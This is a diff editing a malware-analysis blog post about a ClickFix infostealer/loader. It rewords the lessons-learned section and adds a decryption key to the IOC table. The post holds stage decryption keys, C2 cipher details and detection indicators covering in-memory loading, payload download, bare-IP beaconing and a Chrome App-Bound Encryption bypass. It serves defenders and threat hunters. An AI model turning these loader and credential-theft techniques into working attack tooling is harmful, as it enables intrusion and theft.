-What I can say with evidence: it's a **modern infostealer/loader hybrid**. Built in C++ with MSVC, compiled days before delivery, protected by decoy imports and three home-made string schemes, and it ships its own Chrome App-Bound Encryption bypass.
+What I can say with evidence is that it's a **modern infostealer/loader hybrid**, built in C++ with MSVC, compiled days before delivery, protected by decoy imports and three home-made string schemes, and it ships its own Chrome App-Bound Encryption bypass.
 
 ## IOCs
 
@@ -486,6 +488,7 @@ Stage 4: imphash `791251b8bef78a001e6f932df4ccc24b`.
 | 5 → 6 | AES-256-CBC + reverse | `79e9642c51f5dced9d7a554c880c01b2028b16ba2977267aa46c18cd11008788` | `26f2a0e3277fd586f77e190d5eb41f15` |
 | C2 traffic | RC4 + Base64 | `10dda87d124c6c60368b7b814dad0279c3c7f03e86d58df8d9458523b24ea1` | |
 | ABE shellcode | Custom Feistel | `01579a9a8e53e206465e9fc8745625b2` | |
+| x64 loader stub | Custom Feistel | `3133771047b194fbaec6681cc96f4a43` | |
 
 ## MITRE ATT&CK
 
@@ -515,7 +518,7 @@ Stage 4: imphash `791251b8bef78a001e6f932df4ccc24b`.
 - **Script Block Logging (4104):** `Add-Type` with `VirtualAlloc` + `CreateThread`; `Aes]::Create()` next to `DownloadData`; class `TR1991`.
 - **Network:** PowerShell hitting a bare IP on :80; a non-browser process requesting `ipinfo.io/what-is-my-ip`; POSTs to `*/nfront.php`.
 - **Chrome:** a non-Chrome process creating a named pipe that `chrome.exe` connects to; COM activation of the elevation service from an injected thread.
-- **YARA hunting leads.** The byte strings are taken from these samples. Neither rule has been tested against anything else.
+- **YARA hunting leads.** The byte strings are taken from these samples, and I haven't tested either rule against anything else, so treat them as a starting point.
 
 ```yara
 rule ClickFix_XTEA_PE_Loader_Stub
@@ -545,14 +548,14 @@ rule ClickFix_Stage6_Payload_Keys
 
 ## Lessons learned
 
-1. **Check what you're looking at before you reverse it.** Twice in this chain, "impossible obfuscation" turned out to be something way simpler: AES ciphertext in IDA, and a whole memory image stored backwards. Both times the fix was checking structure, not reading harder: entropy, size versus block size, and whether the epilogues make sense backwards.
-2. **Don't trust negative results.** "No crypto constants found" sounded like a custom cipher. It was standard AES in a reversed image.
-3. **Hook at the boundary where secrets cross into an API.** The emulator crashed on an anti-emulation fault. Didn't matter, because the key had already gone through `CryptImportKey`.
-4. **Decoy imports are cheap and they work.** 296 imports that never run make any import-based verdict meaningless. Cross-references into encrypted data were way more useful than the import table.
-5. **Sandboxes would've said "benign".** A hosting-ASN check, CPU-burn loops and a deliberate fault are all aimed at automated analysis.
-6. **Small environment details break your analysis.** `curl` vs `curl.exe`, and per-visit tokens that expire, both looked like "the server is down".
-7. **Defence still has easy wins.** Every layer started with a user pasting a command into Win+R. Run-dialog monitoring, Script Block Logging, and teaching people that *no real CAPTCHA ever asks you to open Run* would each have stopped this at step one.
+1. **Check what you're looking at before you reverse it.** Twice in this chain "impossible obfuscation" turned out to be something way simpler, AES ciphertext in IDA and a whole memory image stored backwards. Both times the fix was checking the structure instead of staring harder: entropy, size vs block size, and whether the epilogues make more sense backwards.
+2. **Don't trust negative results.** "No crypto constants found" made me think it's some custom cipher, and it was just standard AES in a reversed image.
+3. **Hook where the secrets go into an API.** The emulator crashed on an anti-emulation fault and it didn't matter at all, because the key had already gone through `CryptImportKey`.
+4. **Decoy imports are cheap and they work.** 296 imports that never run make any verdict based on imports useless. Cross-references into the encrypted data were way more useful than the import table.
+5. **Sandboxes would've said "benign".** The hosting-ASN check, the CPU-burn loops and the deliberate fault are all aimed at automated analysis.
+6. **Small stuff in your environment breaks your analysis.** `curl` vs `curl.exe`, tokens that expire, and a download that got cut off without me noticing. The first two looked like "the server is down", the last one I only caught at the very end.
+7. **Defence still has easy wins.** Every layer started with someone pasting a command into Win+R. Run-dialog monitoring, Script Block Logging, or just teaching people that *no real CAPTCHA ever asks you to open Run* would have stopped this at step one.
 
 ## Appendix: reproduce it
 
-The full static unpacker for Stage 6 (`unpack_stage6.py`), the RC4/table/Feistel string decoders, and the cross-reference script are about 300 lines of Python using `pefile`, `capstone` and `cryptography`. Run against the hashes above, they reproduce every artifact in this post without executing any of it.
+The full static unpacker for Stage 6 (`unpack_stage6.py`), the RC4/table/Feistel string decoders and the cross-reference script are about 300 lines of Python using `pefile`, `capstone` and `cryptography`. Run them against the hashes above and they reproduce every artifact in this post without executing any of it.
